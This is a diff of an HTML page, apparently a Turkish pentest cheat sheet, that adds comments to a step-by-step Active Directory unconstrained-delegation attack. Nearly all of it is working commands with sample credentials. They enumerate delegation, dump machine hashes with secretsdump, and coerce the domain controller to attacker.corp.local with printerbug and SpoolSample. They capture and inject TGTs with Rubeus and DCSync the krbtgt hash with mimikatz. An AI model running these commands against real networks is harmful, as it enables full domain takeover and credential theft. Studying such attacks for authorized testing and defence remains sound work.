@@ -389,7 +389,8 @@
                 <div class="tab-panel" role="tabpanel" id="panel-linux" aria-labelledby="tab-linux">
           <div class="cmd">
             <h3><span class="n">1</span>Delegation açık bilgisayarları bul</h3>
-            <div class="code" data-lang="bash"><pre><code>impacket-findDelegation corp.local/jdoe:'Winter2025!' -dc-ip 10.0.0.10
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># delegation tanımlı bütün hesapları ve delegation türünü listeler</span>
+impacket-findDelegation corp.local/jdoe:'Winter2025!' -dc-ip 10.0.0.10
 
 <span class="cm"># NetExec</span>
 nxc ldap 10.0.0.10 -u jdoe -p 'Winter2025!' --trusted-for-delegation</code></pre></div>
@@ -397,7 +398,8 @@ nxc ldap 10.0.0.10 -u jdoe -p 'Winter2025!' --trusted-for-delegation</code></pre
 
           <div class="cmd">
             <h3><span class="n">2</span>SRV01$ machine account'unun hash'ini al</h3>
-            <div class="code" data-lang="bash"><pre><code>impacket-secretsdump corp.local/jdoe:'Winter2025!'@10.0.0.21</code></pre></div>
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># jdoe SRV01'de local admin; SRV01$ hash'i LSA secret'lardan çekilir</span>
+impacket-secretsdump corp.local/jdoe:'Winter2025!'@10.0.0.21</code></pre></div>
           </div>
 
           <div class="cmd">
@@ -414,7 +416,8 @@ python3 krbrelayx.py -hashes :3f9a1c2e7b4d58e0a6c1f2d39b7e4a05</code></pre></div
 
           <div class="cmd">
             <h3><span class="n">4</span>DC'yi coerce et</h3>
-            <div class="code" data-lang="bash"><pre><code>python3 printerbug.py corp.local/jdoe:'Winter2025!'@10.0.0.10 attacker.corp.local
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># MS-RPRN ile DC01'i attacker.corp.local'a coerce eder</span>
+python3 printerbug.py corp.local/jdoe:'Winter2025!'@10.0.0.10 attacker.corp.local
 
 <span class="cm"># NetExec</span>
 nxc smb 10.0.0.10 -u jdoe -p 'Winter2025!' -M coerce_plus -o LISTENER=attacker.corp.local</code></pre></div>
@@ -422,7 +425,8 @@ nxc smb 10.0.0.10 -u jdoe -p 'Winter2025!' -M coerce_plus -o LISTENER=attacker.c
 
           <div class="cmd">
             <h3><span class="n">5</span>TGT ile DCSync</h3>
-            <div class="code" data-lang="bash"><pre><code>export KRB5CCNAME='DC01$@CORP.LOCAL_krbtgt@CORP.LOCAL.ccache'
+            <div class="code" data-lang="bash"><pre><code><span class="cm"># krbrelayx'in kaydettiği DC01$ TGT'si</span>
+export KRB5CCNAME='DC01$@CORP.LOCAL_krbtgt@CORP.LOCAL.ccache'
 impacket-secretsdump -k -no-pass dc01.corp.local -just-dc-user krbtgt</code></pre></div>
           </div>
 
@@ -431,12 +435,14 @@ impacket-secretsdump -k -no-pass dc01.corp.local -just-dc-user krbtgt</code></pr
         <div class="tab-panel" role="tabpanel" id="panel-windows" aria-labelledby="tab-windows" hidden>
           <div class="cmd">
             <h3><span class="n">1</span>Delegation açık bilgisayarları bul</h3>
-            <div class="code" data-lang="powershell"><pre><code>Get-ADComputer -Filter {TrustedForDelegation -eq $true -and PrimaryGroupID -eq 515} | Select-Object Name</code></pre></div>
+            <div class="code" data-lang="powershell"><pre><code><span class="cm"># PrimaryGroupID 515: DC'ler dışındaki bilgisayarlar (DC'lerde delegation zaten açık)</span>
+Get-ADComputer -Filter {TrustedForDelegation -eq $true -and PrimaryGroupID -eq 515} | Select-Object Name</code></pre></div>
           </div>
 
           <div class="cmd">
             <h3><span class="n">2</span>SRV01'de TGT'leri dinle</h3>
-            <div class="code" data-lang="cmd"><pre><code>Rubeus.exe monitor /interval:5 /filteruser:DC01$ /nowrap
+            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: 5 saniyede bir yeni gelen TGT'lere bakar, yalnızca DC01$'ınkileri gösterir</span>
+Rubeus.exe monitor /interval:5 /filteruser:DC01$ /nowrap
 
 <span class="cm">:: bellekte zaten olan TGT'ler</span>
 Rubeus.exe dump /service:krbtgt /nowrap</code></pre></div>
@@ -444,13 +450,16 @@ Rubeus.exe dump /service:krbtgt /nowrap</code></pre></div>
 
           <div class="cmd">
             <h3><span class="n">3</span>DC'yi coerce et</h3>
-            <div class="code" data-lang="cmd"><pre><code>SpoolSample.exe dc01.corp.local srv01.corp.local</code></pre></div>
+            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: DC01'i SRV01'e coerce eder; DC01$ TGT'si SRV01'in belleğine düşer</span>
+SpoolSample.exe dc01.corp.local srv01.corp.local</code></pre></div>
           </div>
 
           <div class="cmd">
             <h3><span class="n">4</span>TGT ile DCSync</h3>
-            <div class="code" data-lang="cmd"><pre><code>Rubeus.exe ptt /ticket:doIFvjCCBbqgAwIBBaEDAgEWooIEsjCC...
+            <div class="code" data-lang="cmd"><pre><code><span class="cm">:: monitor'ün yazdığı base64 TGT'yi oturuma yükler</span>
+Rubeus.exe ptt /ticket:doIFvjCCBbqgAwIBBaEDAgEWooIEsjCC...
 
+<span class="cm">:: DC01$ olarak DCSync</span>
 mimikatz.exe "lsadump::dcsync /domain:corp.local /user:krbtgt" exit</code></pre></div>
           </div>
 
